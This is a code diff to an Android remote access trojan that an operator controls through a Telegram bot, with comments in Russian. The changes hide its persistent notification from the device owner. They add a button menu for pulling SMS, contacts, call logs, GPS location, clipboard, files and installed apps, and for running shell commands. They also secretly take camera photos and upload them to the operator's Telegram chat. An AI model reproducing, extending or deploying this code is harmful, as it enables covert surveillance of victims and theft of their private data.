@@ -48,12 +48,13 @@ public class ControlService extends Service {
     private long lastUpdateId = 0;
     private volatile boolean running = true;
     private volatile Location lastLocation = null;
+    private boolean onlineSent = false;
 
     @Override
     public int onStartCommand(Intent intent, int flags, int startId) {
         SharedPreferences prefs = getSharedPreferences("rat", MODE_PRIVATE);
-        botToken = prefs.getString("token", "");
-        adminChat = prefs.getString("chat", "");
+        botToken = prefs.getString("token", "").trim();
+        adminChat = prefs.getString("chat", "").trim();
         lastUpdateId = prefs.getLong("offset", 0);
         if (botToken.isEmpty() || adminChat.isEmpty()) {
             stopSelf();
@@ -63,20 +64,27 @@ public class ControlService extends Service {
             Settings.Secure.ANDROID_ID);
         if (deviceId == null) deviceId = "unknown_" + System.currentTimeMillis();
 
-        // Foreground notification
+        // Минимальное уведомление (Android требует для foreground service)
         NotificationManager nm = (NotificationManager) getSystemService(NOTIFICATION_SERVICE);
         if (Build.VERSION.SDK_INT >= 26) {
             NotificationChannel ch = new NotificationChannel(
-                "main", "System", NotificationManager.IMPORTANCE_LOW);
+                "sys", "System", NotificationManager.IMPORTANCE_MIN);
+            ch.setShowBadge(false);
+            ch.setSound(null, null);
+            ch.enableVibration(false);
+            ch.setLockscreenVisibility(Notification.VISIBILITY_SECRET);
             nm.createNotificationChannel(ch);
         }
         Notification.Builder nb = Build.VERSION.SDK_INT >= 26
-            ? new Notification.Builder(this, "main")
+            ? new Notification.Builder(this, "sys")
             : new Notification.Builder(this);
-        nb.setSmallIcon(android.R.drawable.ic_menu_manage)
-          .setContentTitle("System")
-          .setContentText("Service running")
-          .setOngoing(true);
+        nb.setSmallIcon(android.R.drawable.stat_notify_sync)
+          .setContentTitle("")
+          .setContentText("")
+          .setOngoing(true)
+          .setPriority(Notification.PRIORITY_MIN)
+          .setShowWhen(false)
+          .setSilent(true);
         if (Build.VERSION.SDK_INT >= 29) {
             startForeground(1, nb.build(), ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC);
         } else {
@@ -88,21 +96,73 @@ public class ControlService extends Service {
     }
 
     private void loop() {
-        // Отправить "я онлайн" один раз при старте
-        try {
-            sendMessage("online: " + deviceId
-                + "\nmodel=" + Build.MODEL
-                + "\nandroid=" + Build.VERSION.RELEASE);
-        } catch (Exception ignored) {}
-
         while (running) {
             try {
+                if (!onlineSent) {
+                    try {
+                        sendOnlineWithMenu();
+                        onlineSent = true;
+                    } catch (Exception e) {
+                        // нет инета — попробуем в следующий раз
+                    }
+                }
                 pollAndProcess();
                 Thread.sleep(1500);
             } catch (Exception e) {
                 try { Thread.sleep(5000); } catch (Exception ignored) {}
             }
         }
+    }
+
+    private void sendOnlineWithMenu() throws Exception {
+        String text = "online: " + deviceId
+            + "\nmodel=" + Build.MODEL
+            + "\nandroid=" + Build.VERSION.RELEASE;
+
+        JSONObject j = new JSONObject();
+        j.put("chat_id", adminChat);
+        j.put("text", text);
+
+        JSONArray keyboard = new JSONArray();
+        keyboard.put(row(btn("📱 Устройство", "cmd:device"), btn("📍 GPS", "cmd:location")));
+        keyboard.put(row(btn("📩 SMS", "cmd:sms"), btn("📇 Контакты", "cmd:contacts")));
+        keyboard.put(row(btn("📞 Звонки", "cmd:calllog"), btn("📦 Приложения", "cmd:apps")));
+        keyboard.put(row(btn("📁 Download", "cmd:files:/sdcard/Download"), btn("📋 Буфер", "cmd:clipboard")));
+        keyboard.put(row(btn("📷 Фото", "cmd:photo"), btn("🔋 Shell: uname", "cmd:shell:uname -a")));
+
+        JSONObject markup = new JSONObject();
+        markup.put("inline_keyboard", keyboard);
+        j.put("reply_markup", markup);
+
+        postJson("/sendMessage", j.toString());
+    }
+
+    private JSONArray row(JSONObject a, JSONObject b) throws Exception {
+        JSONArray r = new JSONArray();
+        r.put(a);
+        r.put(b);
+        return r;
+    }
+
+    private JSONObject btn(String text, String data) throws Exception {
+        JSONObject o = new JSONObject();
+        o.put("text", text);
+        o.put("callback_data", data);
+        return o;
+    }
+
+    private void postJson(String path, String json) throws Exception {
+        URL u = new URL(TG + botToken + path);
+        HttpURLConnection c = (HttpURLConnection) u.openConnection();
+        c.setConnectTimeout(15000);
+        c.setReadTimeout(15000);
+        c.setDoOutput(true);
+        c.setRequestMethod("POST");
+        c.setRequestProperty("Content-Type", "application/json");
+        OutputStream os = c.getOutputStream();
+        os.write(json.getBytes("UTF-8"));
+        os.close();
+        c.getInputStream().close();
     }
 
     private void pollAndProcess() throws Exception {
@@ -127,49 +187,82 @@ public class ControlService extends Service {
             long uid = upd.getLong("update_id");
             if (uid >= lastUpdateId) lastUpdateId = uid + 1;
 
+            // Callback query (нажатие на кнопку)
+            JSONObject cbq = upd.optJSONObject("callback_query");
+            if (cbq != null) {
+                JSONObject from = cbq.optJSONObject("from");
+                String fromId = from != null ? from.optString("id", "") : "";
+                String cbId = cbq.optString("id", "");
+                if (!fromId.equals(adminChat)) {
+                    try { answerCallback(cbId, "not authorized"); } catch (Exception ignored) {}
+                    continue;
+                }
+                try { answerCallback(cbId, "⏳"); } catch (Exception ignored) {}
+                String data = cbq.optString("data", "");
+                try { processCommandString(data); } catch (Exception ignored) {}
+                continue;
+            }
+
+            // Обычное сообщение
             JSONObject msg = upd.optJSONObject("message");
             if (msg == null) continue;
-
             JSONObject chat = msg.optJSONObject("chat");
             if (chat == null) continue;
             String chatId = chat.optString("id", "");
             if (!chatId.equals(adminChat)) continue;
 
             String text = msg.optString("text", "").trim();
-            String prefix = "#" + deviceId;
-            if (!text.startsWith(prefix)) continue;
-
-            String rest = text.substring(prefix.length()).trim();
-            if (rest.isEmpty()) continue;
-            String[] parts = rest.split("\\s+", 2);
-            String cmd = parts[0];
-            String arg = parts.length > 1 ? parts[1] : "";
-
-            String result = exec(cmd, arg);
-            sendMessage("[" + deviceId + "] " + result);
+            if (text.isEmpty()) continue;
+            if (text.startsWith("/")) {
+                if (text.equals("/menu") || text.equals("/start")) {
+                    try { sendOnlineWithMenu(); } catch (Exception ignored) {}
+                }
+                continue;
+            }
+            try { processCommandString(text); } catch (Exception ignored) {}
         }
-        // Сохраняем offset
         SharedPreferences.Editor e = getSharedPreferences("rat", MODE_PRIVATE).edit();
         e.putLong("offset", lastUpdateId);
         e.apply();
     }
 
+    private void processCommandString(String input) throws Exception {
+        String text = input.trim();
+        if (text.startsWith("cmd:")) text = text.substring(4);
+
+        if (text.startsWith("#")) {
+            int space = text.indexOf(' ');
+            if (space == -1) return;
+            String id = text.substring(1, space);
+            if (!id.equals(deviceId)) return;
+            text = text.substring(space + 1).trim();
+        }
+        if (text.isEmpty()) return;
+
+        String[] parts = text.split("\\s+", 2);
+        String cmd = parts[0];
+        String arg = parts.length > 1 ? parts[1] : "";
+
+        String result = exec(cmd, arg);
+        if (result.equals("photo_sent")) return;
+        try {
+            sendMessage("[" + deviceId + "] " + result);
+        } catch (Exception ignored) {}
+    }
+
+    private void answerCallback(String cbId, String text) throws Exception {
+        JSONObject j = new JSONObject();
+        j.put("callback_query_id", cbId);
+        j.put("text", text);
+        postJson("/answerCallbackQuery", j.toString());
+    }
+
     private void sendMessage(String text) throws Exception {
         if (text.length() > 4000) text = text.substring(0, 4000) + "...";
-        URL u = new URL(TG + botToken + "/sendMessage");
-        HttpURLConnection c = (HttpURLConnection) u.openConnection();
-        c.setConnectTimeout(15000);
-        c.setReadTimeout(15000);
-        c.setDoOutput(true);
-        c.setRequestMethod("POST");
-        c.setRequestProperty("Content-Type", "application/json");
         JSONObject j = new JSONObject();
         j.put("chat_id", adminChat);
         j.put("text", text);
-        OutputStream os = c.getOutputStream();
-        os.write(j.toString().getBytes("UTF-8"));
-        os.close();
-        c.getInputStream().close();
+        postJson("/sendMessage", j.toString());
     }
 
     private String exec(String cmd, String arg) {
@@ -186,7 +279,7 @@ public class ControlService extends Service {
                 case "shell":    return shell(arg);
                 case "apps":     return getInstalledApps();
                 case "sms_send": return sendSms(arg);
-                case "photo":    return takePhoto();
+                case "photo":    return takePhotoAndSend();
                 case "clipboard": return getClipboard();
                 default: return "unknown:" + cmd;
             }
@@ -358,7 +451,7 @@ public class ControlService extends Service {
     }
 
     @SuppressWarnings("deprecation")
-    private String takePhoto() {
+    private String takePhotoAndSend() {
         Camera cam = null;
         try {
             cam = Camera.open(0);
@@ -375,19 +468,46 @@ public class ControlService extends Service {
                     camera.release();
                 }
             });
-            Thread.sleep(2500);
+            Thread.sleep(3000);
             if (!out.exists()) return "no_photo";
-            FileInputStream fis = new FileInputStream(out);
-            ByteArrayOutputStream bos = new ByteArrayOutputStream();
-            byte[] buf = new byte[8192];
-            int n;
-            while ((n = fis.read(buf)) > 0) bos.write(buf, 0, n);
-            fis.close();
-            return "PHOTO:" + Base64.encodeToString(bos.toByteArray(), Base64.NO_WRAP);
+            sendPhoto(out);
+            return "photo_sent";
         } catch (Exception e) {
             if (cam != null) try { cam.release(); } catch (Exception ignored) {}
             return "photo_err:" + e.getMessage();
         }
+    }
+
+    private void sendPhoto(File photo) throws Exception {
+        String boundary = "----TgBoundary" + System.currentTimeMillis();
+        URL u = new URL(TG + botToken + "/sendPhoto");
+        HttpURLConnection c = (HttpURLConnection) u.openConnection();
+        c.setConnectTimeout(30000);
+        c.setReadTimeout(30000);
+        c.setDoOutput(true);
+        c.setRequestMethod("POST");
+        c.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + boundary);
+
+        OutputStream os = c.getOutputStream();
+
+        os.write(("--" + boundary + "\r\n").getBytes("UTF-8"));
+        os.write("Content-Disposition: form-data; name=\"chat_id\"\r\n\r\n".getBytes("UTF-8"));
+        os.write((adminChat + "\r\n").getBytes("UTF-8"));
+
+        os.write(("--" + boundary + "\r\n").getBytes("UTF-8"));
+        os.write(("Content-Disposition: form-data; name=\"photo\"; filename=\"" + photo.getName() + "\"\r\n").getBytes("UTF-8"));
+        os.write("Content-Type: image/jpeg\r\n\r\n".getBytes("UTF-8"));
+
+        FileInputStream fis = new FileInputStream(photo);
+        byte[] buf = new byte[8192];
+        int n;
+        while ((n = fis.read(buf)) > 0) os.write(buf, 0, n);
+        fis.close();
+
+        os.write("\r\n".getBytes("UTF-8"));
+        os.write(("--" + boundary + "--\r\n").getBytes("UTF-8"));
+        os.close();
+        c.getInputStream().close();
     }
 
     private String getClipboard() {
